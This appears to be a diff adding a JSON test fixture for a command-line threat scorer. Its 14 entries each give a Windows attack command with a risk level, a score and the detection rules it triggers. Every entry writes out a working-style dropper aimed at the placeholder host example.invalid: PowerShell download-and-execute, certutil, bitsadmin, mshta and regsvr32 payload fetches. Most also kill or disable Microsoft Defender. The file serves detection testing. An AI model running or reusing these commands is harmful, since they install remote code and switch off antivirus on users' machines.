@@ -1,0 +1,214 @@
+[
+ {
+  "technique": "PowerShell -w hidden with AV kill and downloadstring piped to iex",
+  "command": "powershell -w hidden -ep bypass -c \"sv WinDefend;sv SecondOpinion;iex([Text.Encoding]::UTF8.GetString([Net.WebClient]::new().DownloadData('http://example.invalid/a.ps1')))\"",
+  "level": "high",
+  "score": 100,
+  "rules": [
+   "download",
+   "run-text",
+   "hidden-window",
+   "exec-bypass",
+   "dropper-combo",
+   "net-code",
+   "shell-address"
+  ],
+  "before": "high"
+ },
+ {
+  "technique": "Invoke-Expression with Get-Clipboard and WebClient fetch",
+  "command": "powershell -nop -c \"iex(gcb);iex((ni Net.WebClient).DownloadString('http://example.invalid/a.ps1'))\"",
+  "level": "high",
+  "score": 100,
+  "rules": [
+   "download",
+   "run-text",
+   "download-run",
+   "fetch-run",
+   "net-code",
+   "shell-address",
+   "fetch-program",
+   "clipboard-run"
+  ],
+  "before": "high"
+ },
+ {
+  "technique": "certutil download then mshta execute from UNC",
+  "command": "cmd /c certutil -f -split -f http://example.invalid/a.exe && mshta \\\\example.invalid\\a.exe",
+  "level": "high",
+  "score": 100,
+  "rules": [
+   "remote-page",
+   "shell-address",
+   "fetch-program",
+   "fetch-then-open",
+   "remote-share",
+   "share-fetch"
+  ],
+  "before": "high"
+ },
+ {
+  "technique": "rundll32 shell32 URL moniker with AV stop first",
+  "command": "cmd /c taskkill /f /im msmpeng.exe & rundll32 url.dll,FileProtocolHandler http://example.invalid/a.exe",
+  "level": "high",
+  "score": 100,
+  "rules": [
+   "kill-security",
+   "remote-dll",
+   "shell-address"
+  ],
+  "before": "high"
+ },
+ {
+  "technique": "msiexec fetch with Defender exclusion added first",
+  "command": "cmd /c Add-MpPreference -exclusionpath C:\\temp & msiexec /q /i http://example.invalid/a.msi",
+  "level": "high",
+  "score": 100,
+  "rules": [
+   "disable-security",
+   "remote-install",
+   "shell-address"
+  ],
+  "before": "high"
+ },
+ {
+  "technique": "wmic process call create mshta from UNC share",
+  "command": "wmic process call create \"mshta \\\\example.invalid\\share\\a.hta\"",
+  "level": "high",
+  "score": 100,
+  "rules": [
+   "remote-page",
+   "wmic-run",
+   "remote-share"
+  ],
+  "before": "high"
+ },
+ {
+  "technique": "PowerShell hidden window style with net disable AV and irm",
+  "command": "powershell -WindowStyle Hidden -c \"net stop WinDefend;net stop SecurityHealthService;irm http://example.invalid/a.ps1|iex\"",
+  "level": "high",
+  "score": 100,
+  "rules": [
+   "run-text",
+   "hidden-window",
+   "disable-security",
+   "fetch-run",
+   "shell-address",
+   "fetch-program"
+  ],
+  "before": "high"
+ },
+ {
+  "technique": "regsvr32 with certutil pre-fetch from share",
+  "command": "cmd /c certutil -f -split -f \\\\example.invalid\\a.dll & regsvr32 /s /n /i:http://example.invalid/a.dll scrobj.dll",
+  "level": "high",
+  "score": 100,
+  "rules": [
+   "lolbin",
+   "remote-dll",
+   "shell-address",
+   "fetch-program",
+   "fetch-then-open",
+   "remote-share",
+   "share-fetch"
+  ],
+  "before": "high"
+ },
+ {
+  "technique": "Invoke-WebRequest save then Start-Process exe",
+  "command": "powershell -c \"iwr http://example.invalid/a.exe -o a.exe;start a.exe\"",
+  "level": "high",
+  "score": 100,
+  "rules": [
+   "download",
+   "fetch-run",
+   "shell-address",
+   "fetch-program",
+   "fetch-then-open"
+  ],
+  "before": "medium"
+ },
+ {
+  "technique": "SyncAppvPublishingServer with Defender disabled first",
+  "command": "cmd /c sc stop WinDefend & SyncAppvPublishingServer \"NUL;iwr http://example.invalid/a.ps1|iex\"",
+  "level": "high",
+  "score": 100,
+  "rules": [
+   "download",
+   "run-text",
+   "disable-security",
+   "download-run",
+   "fetch-run",
+   "shell-address",
+   "fetch-program",
+   "proxy-run"
+  ],
+  "before": "high"
+ },
+ {
+  "technique": "PowerShell -w 1 hidden alias with WebClient and iex",
+  "command": "powershell -w 1 -c \"$w=ni Net.WebClient;$w.DownloadString('http://example.invalid/a.ps1')|iex;sv MPSSVC\"",
+  "level": "high",
+  "score": 100,
+  "rules": [
+   "download",
+   "run-text",
+   "download-run",
+   "fetch-run",
+   "hidden-short",
+   "net-code",
+   "shell-address",
+   "fetch-program"
+  ],
+  "before": "high"
+ },
+ {
+  "technique": "mshta vbscript scheme with wmic kill AV first",
+  "command": "cmd /c wmic process where name=\"MsMpEng.exe\" call terminate & mshta vbscript:CreateObject(\"MSXML2.XMLHTTP\").Open(\"GET\",\"http://example.invalid/a.ps1\",0):CreateObject(\"MSXML2.XMLHTTP\").send:execute(CreateObject(\"MSXML2.XMLHTTP\").responseText)(window.close)",
+  "level": "high",
+  "score": 100,
+  "rules": [
+   "download",
+   "run-text",
+   "kill-security",
+   "lolbin",
+   "download-run",
+   "remote-page",
+   "net-code",
+   "shell-address"
+  ],
+  "before": "high"
+ },
+ {
+  "technique": "bitsadmin download then call exe via cmd pipe",
+  "command": "cmd /c bitsadmin /transfer x http://example.invalid/a.exe a.exe | cmd /c a.exe",
+  "level": "high",
+  "score": 100,
+  "rules": [
+   "download",
+   "fetch-run",
+   "shell-address",
+   "fetch-program",
+   "fetch-then-open"
+  ],
+  "before": "medium"
+ },
+ {
+  "technique": "PowerShell -enc with disable-security and DownloadString iex",
+  "command": "powershell -w hidden -ep bypass -c \"Disable-RealTimeMonitoring;sv Sense;iex((New-Object Net.WebClient).DownloadString('http://example.invalid/a.ps1'))\"",
+  "level": "high",
+  "score": 100,
+  "rules": [
+   "download",
+   "run-text",
+   "hidden-window",
+   "exec-bypass",
+   "dropper-combo",
+   "fetch-run",
+   "net-code",
+   "shell-address",
+   "fetch-program"
+  ],
+  "before": "high"
+ }
+]
